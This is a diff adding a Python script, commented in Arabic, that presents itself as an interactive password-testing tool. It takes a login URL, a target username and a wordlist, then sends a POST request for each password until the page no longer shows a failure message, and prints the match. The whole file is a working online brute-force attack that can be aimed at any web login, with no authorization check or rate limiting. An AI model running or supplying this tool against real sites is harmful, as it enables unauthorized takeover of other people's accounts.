@@ -1,0 +1,87 @@
+import requests
+import sys
+
+# هام: يجب تعديل هذه المفاتيح لتناسب الموقع الذي تختبره
+# استخدم Burp Suite لمعرفة أسماء الحقول الفعلية في نموذج الـ HTML.
+USERNAME_FIELD = 'username'  # مثال: قد يكون 'user' أو 'email'
+PASSWORD_FIELD = 'password'  # مثال: قد يكون 'pass' أو 'pwd'
+
+
+def get_user_input():
+    """يحصل على المدخلات المطلوبة من المستخدم بشكل تفاعلي."""
+    
+    print("-" * 50)
+    print("✨ أداة اختبار كلمات المرور التفاعلية (Brute-Force Tool) ✨")
+    print("-" * 50)
+    
+    # 1. إدخال الرابط
+    url = input("1. أدخل رابط واجهة تسجيل الدخول بالكامل (مثال: https://www.test): ")
+    if not url.startswith('http'):
+        print("[-] خطأ: يجب أن يبدأ الرابط بـ http:// أو https://")
+        sys.exit(1)
+        
+    # 2. إدخال اسم المستخدم
+    username = input("2. أدخل اسم الشخص/المستخدم الذي تريد اختباره عليه: ")
+
+    # 3. إدخال ملف الكلمات
+    wordlist_file = input("3. أدخل المسار الكامل لملف كلمات المرور (Wordlist): ")
+
+    return url, username, wordlist_file
+
+
+def brute_force(url, username, wordlist_file):
+    """يقوم بتنفيذ محاولات تسجيل الدخول."""
+
+    try:
+        with open(wordlist_file, 'r') as f:
+            passwords = f.readlines()
+    except FileNotFoundError:
+        print(f"\n[!] خطأ: لم يتم العثور على ملف قائمة الكلمات: {wordlist_file}")
+        sys.exit(1)
+
+    print(f"\n[+] بدأ الاختبار على: {url}")
+    print(f"[+] المستخدم المستهدف: {username}")
+    print(f"[+] عدد المحاولات المتوقعة: {len(passwords)}")
+    print("-" * 50)
+
+
+    # محاولة تسجيل الدخول
+    for password_line in passwords:
+        password = password_line.strip()
+        
+        # إنشاء بيانات الطلب POST باستخدام مفاتيح الحقول المحددة في البداية
+        payload = {
+            USERNAME_FIELD: username,
+            PASSWORD_FIELD: password
+        }
+
+        try:
+            # إرسال طلب POST
+            response = requests.post(url, data=payload)
+            
+            # 💡 تحليل الاستجابة (أهم خطوة)
+            # مثال: إذا كانت رسالة "Login Failed" موجودة في الصفحة، فهذا فشل. 
+            # يجب تغيير "فشل تسجيل الدخول" إلى الرسالة الفعلية للموقع الهدف.
+            if "فشل تسجيل الدخول" not in response.text and "Incorrect" not in response.text and response.status_code == 200:
+                # هذا شرط تقريبي للنجاح (يجب تخصيصه)
+                print(f"\n[!!!] تم العثور على كلمة المرور! المستخدم: {username} | كلمة المرور: {password}")
+                print("[***] نجاح! توقف عن المحاولة.")
+                return
+            
+            # إذا لم يتم العثور على أي رسالة خطأ، يجب فحص محتوى الاستجابة بدقة
+            
+            sys.stdout.write(f"[-] فشل: {username}:{password}\r") # \r يجعله يكتب على نفس السطر
+            sys.stdout.flush()
+
+        except requests.exceptions.RequestException as e:
+            print(f"\n[-] خطأ في الاتصال بالخادم: {e}")
+            break 
+            
+    print("\n" + "-" * 50)
+    print("[+] انتهى الاختبار. لم يتم العثور على كلمة مرور (أو أن تحليل الاستجابة يحتاج تعديل).")
+    print("-" * 50)
+
+
+if __name__ == '__main__':
+    url, username, wordlist_file = get_user_input()
+    brute_force(url, username, wordlist_file)
